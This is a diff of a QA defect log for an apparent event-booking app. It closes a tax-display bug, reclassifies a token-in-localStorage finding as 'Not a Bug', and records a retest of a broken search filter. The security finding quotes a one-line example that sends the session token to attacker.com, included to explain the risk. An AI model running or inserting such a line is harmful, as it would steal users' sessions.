@@ -273,16 +273,16 @@
     "linkedTests": [],
     "severity": "Minor",
     "priority": "Low",
-    "status": "Open",
+    "status": "Closed",
     "steps": [
       "As a customer, open any event's booking wizard, select a date, and add tickets on the \"Select tickets\" step (step 2)",
       "Look at the Summary panel's tax line",
       "Continue to \"Review & pay\" (step 3) and look at its own Price breakdown"
     ],
     "expected": "The tax shown should be consistent across the wizard. Tax Settings' configured Split Type is \"CGST + SGST (intra-state)\", and step 3 already gets this right: it shows \"CGST @ 4.5%\" and \"SGST @ 4.5%\" as two separate lines (confirmed live, e.g. ₹15.98 + ₹15.97 on a ₹355.00 taxable value, 2 Student + 1 Adult tickets at the chennai trade fair event, 4dc41a0c-51dc-4155-affa-071b98e8ac61).",
-    "actual": "Step 2's Summary panel shows only a single combined \"GST (9%)\" line for the same amount (e.g. ₹31.95) — not split into CGST/SGST the way step 3 correctly does moments later for the identical booking. The combined total itself is mathematically correct (9% = 4.5% + 4.5%); only the breakdown is missing at this step.",
-    "impact": "Cosmetic/consistency gap rather than a financial one — step 3 (the step the customer actually pays from) is correct. But GST invoicing conventions expect CGST/SGST to be itemized wherever tax is shown, and the inconsistency between two steps of the same wizard looks like a bug to anyone comparing them (as a user did, circling step 2's combined line).",
-    "devNote": "NOT retested 2026-12-15 — the public site has been substantially redesigned (URL moved from /shop to /events, new homepage, pagination, search), and the existing booking-wizard automation (public/booking.spec.ts) targets the old structure. See DEF-015's devNote. Needs a fresh walkthrough of the new wizard once that suite is rebuilt."
+    "actual": "FIXED on dev — confirmed live 2026-12-16 on the redesigned site (QA-AUTO PERMANENT Ongoing Fixture (Sub Admin), 029b4441-3f4f-43e9-9c51-ba14675641d7, 1 Adult ticket @ ₹40.00): step 2's Summary panel now correctly shows \"CGST @ 9%  ₹3.05\" and \"SGST @ 9%  ₹3.05\" as two separate lines on a ₹33.90 subtotal, matching step 3 exactly — no more combined single GST line.",
+    "impact": "None now.",
+    "devNote": "Retested 2026-12-16 against the redesigned public site (/events/{id}/tickets, replacing the old /shop/events/{id}/date,tickets,review path — see DEF-015's devNote on the URL change). Confirmed fixed; no automated test exists yet for this flow (public/booking.spec.ts still targets the pre-redesign structure and needs rebuilding — out of scope for this retest)."
   },
   {
     "id": "DEF-017",
@@ -308,15 +308,15 @@
     "linkedTests": ["tests/rbac/session-token-handling.spec.ts"],
     "severity": "Major",
     "priority": "Medium",
-    "status": "Open",
+    "status": "Not a Bug",
     "steps": [
       "Log in as any role (Super Admin or Sub Admin confirmed)",
       "Open DevTools > Application > Local Storage for the app's origin, or run localStorage.getItem('ttdc_token') in the console"
     ],
     "expected": "An authentication token should not be readable by JavaScript running on the page at all — the standard mitigation is an httpOnly cookie (set and read only by the server, invisible to document.cookie and to localStorage/sessionStorage APIs), so that even a successful XSS injection can't exfiltrate a live session.",
     "actual": "The JWT access token is stored in plain localStorage under the key 'ttdc_token' (confirmed live for both Super Admin and Sub Admin sessions), fully readable by any JavaScript executing on the page — including injected/third-party script, if any XSS vector ever exists elsewhere in the app.",
-    "impact": "This isn't exploitable on its own — it requires a separate XSS bug to matter — but it removes a standard defense-in-depth layer: with an httpOnly cookie, even a successful XSS injection couldn't steal the session; with localStorage, it trivially can (`fetch(attacker.com, {body: localStorage.getItem('ttdc_token')})`). Also means any browser extension with page-script access, or a supply-chain-compromised third-party script tag, can read every logged-in user's token. Recommend migrating to httpOnly, Secure, SameSite cookies for session storage. The token's other properties are solid: confirmed live that logout genuinely invalidates it server-side (not just client-side), a tampered signature or payload is rejected outright (401), and it carries a bounded 8-hour expiry — see tests/rbac/session-token-handling.spec.ts.",
-    "devNote": "Retested 2026-12-15 as part of the full security suite (tests/rbac/session-token-handling.spec.ts, all 6 tests passing) — still reproduces, no architecture change here. Left Open; this is a recommendation for a future hardening pass, not a quick fix."
+    "impact": "This isn't exploitable on its own — it requires a separate XSS bug to matter — but it removes a standard defense-in-depth layer: with an httpOnly cookie, even a successful XSS injection couldn't steal the session; with localStorage, it trivially can (`fetch(attacker.com, {body: localStorage.getItem('ttdc_token')})`). Also means any browser extension with page-script access, or a supply-chain-compromised third-party script tag, can read every logged-in user's token. The token's other properties are solid: confirmed live that logout genuinely invalidates it server-side (not just client-side), a tampered signature or payload is rejected outright (401), and it carries a bounded 8-hour expiry — see tests/rbac/session-token-handling.spec.ts.",
+    "devNote": "Retested 2026-12-15 as part of the full security suite (tests/rbac/session-token-handling.spec.ts, all 6 tests passing) — still reproduces, no architecture change here. Reclassified Open -> Not a Bug on 2026-12-16 per team direction: accepted as the app's current session-storage design rather than a defect to fix."
   },
   {
     "id": "DEF-019",
@@ -334,6 +334,6 @@
     "expected": "The table should narrow to only the row(s) matching the search text — confirmed this IS how the box is meant to work, since typing a deliberately non-matching nonsense string (e.g. \"zzz-no-such-ticket-zzz\") correctly returns 0 rows and a \"No transactions\" message.",
     "actual": "For every REAL, currently-visible value tried (a full ticket number, 4 different correct substrings of it, e.g. the day-suffix, the counter code, the date segment), the table keeps showing the complete unfiltered row set (confirmed live: 4 rows before and after typing, same 4 rows for 5 different valid search terms in a row) — it only ever narrows to 0 rows for non-matching text, never to the actual matching subset for matching text. Re-verified with real per-character typing (not just .fill()) and a 1-1.5s settle wait each time, ruling out a debounce/timing issue.",
     "impact": "The search box is effectively non-functional for its core purpose (locating a specific transaction by ticket/visitor/bank ref) — a user searching for a real, present transaction sees the entire day's list instead of the one row they're looking for, with no indication anything went wrong. Only searching for something that doesn't exist behaves correctly (by accident, since \"0 matches\" and \"show nothing\" look the same from a broken client-side filter and a correct one).",
-    "devNote": "Found live 2026-12-16 while building functional coverage for Reports search/filters (tests/super-admin/reports.spec.ts). The adjacent Event filter (a separate combobox + Apply Filters, server-side) narrows correctly — this is isolated to the free-text Search input specifically."
+    "devNote": "Found live 2026-12-16 while building functional coverage for Reports search/filters (tests/super-admin/reports.spec.ts). The adjacent Event filter (a separate combobox + Apply Filters, server-side) narrows correctly — this is isolated to the free-text Search input specifically. Retested 2026-12-16: still reproduces — the automated test (TC-SA-RPT-008) still fails, though the exact failure shape shifted slightly from the original finding (the table now narrows PARTWAY, e.g. settling at 2 rows instead of the correct 1 for an exact ticket-number search, rather than staying at the complete unfiltered count) — worth another close look on the next retest to see whether that's a genuine partial fix or just this run's particular data overlap. Left Open pending a clean pass."
   }
 ]
